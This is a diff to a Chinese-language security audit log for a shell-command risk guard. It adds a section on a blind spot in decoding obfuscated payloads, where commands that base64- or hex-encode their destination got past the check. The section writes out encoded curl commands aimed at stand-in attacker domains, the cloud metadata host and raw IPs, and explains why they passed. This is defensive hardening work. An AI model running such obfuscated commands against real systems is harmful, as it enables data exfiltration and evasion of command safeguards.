@@ -168,9 +168,35 @@ EXTERNALLY_IRREVERSIBLE (compensation advice only)」逐条核，找到 **13 条
 
 **复核确认首页其它宣称成立**：`tuan rewind --pill-undo N` 在 `build_parser()` 里确实注册且 `cli/cmd_rewind.py` 有处理分支；`core/command_risk.py` 顶层常量与函数全部有引用，无第四轮那种「声明解码器却不解」的残留；`child_guard` 的 `ENV_REGRET_DISABLE` / `TUAN_REGRET_SCOPE=off` 读的是**父进程** `os.environ`，命令内 `TUAN_REGRET_DISABLE=1 bash ...` 前缀不影响前像钩子——不是缺口，如实标注。
 
+## 第九轮完善（解码特征的 TLD / IP 盲区）
+
+回头复核第四轮引入的混淆展开，发现 `PAYLOADISH_RE` 本身成了新的判定面漏洞：
+
+| 载荷 | 修复前 |
+|---|---|
+| `curl $(echo <b64 of evil.attacker.example> \| base64 -d)/x` | `assess=PASS`，**YOLO 与确认通道全放行**（std 靠严格模式兜住） |
+| 同形态换成 `evil.dev` / `evil.info` / `metadata.google.internal` / `169.254.169.254` / `1.2.3.4` | 同上，共 6 个 b64 变体 |
+| 对应 `xxd -r -p` hex 形态 2 条 | 同上 |
+
+**根因**：`PAYLOADISH_RE` 只列了固定 TLD 白名单（`com|net|org|io|cn|ru|xyz|top`）
+与命令词/`https?://`；解码产物若为纯 IP 或非常见 TLD 域名，就判「不像载荷」不进入
+`decoded`，`effective` 与按段判定都看不到真实目的地。这是典型的「为控误杀加的门槛
+反而变成绕过」——与第八轮的标注漏写法同源。
+
+**修法**：改用与 `egress_risk` 同口径的通用特征——任意点分域名
+`(?:[A-Za-z0-9-]+\.)+[A-Za-z]{2,}`、任意 IPv4、`https?://`、命令词、`--` 选项，
+不再依赖 TLD 枚举。正常证书/图片 blob（解码不可打印）与纯打印文本不含这些特征，
+实测 9 条良性基线零误杀；`printf ZXZpbC5jb20= | base64 -d` 虽解出 `evil.com`，
+但 `egress_risk` 要求 URL/IP/网络动词语境，纯打印仍正常放行。
+
+**复核确认无需改的**：单 `&` 分段、`<(...)` 进程替换、`sudo`/`env`/`timeout`/`xargs`
+前缀、`curl --resolve` 均已被分段器与统一风险评估覆盖；`WhitelistManager.add` 复用
+`assess`，新混淆形态同样拒绝入白名单。`XDG_CONFIG_HOME=...` 前缀写非 tuan 路径的
+载荷 `assess` 未覆盖，但既有层在两种模式下都拦下，如实标注为边界而非缺口。
+
 ## 验证
 
-- `tests/test_security_audit_hardening.py`：**111 passed**（主路径拦截、良性基线、
+- `tests/test_security_audit_hardening.py`：**126 passed**（主路径拦截、良性基线、
   判定面自身、账本完整性、`-C` / `include` / `.npmrc` 投毒，以及针对本补丁的
   12 条对抗性复核：registry 写法变体、home 侧配置、6 层 include、blobs symlink
   逃逸、解析 IP 端口策略、官方源豁免）。
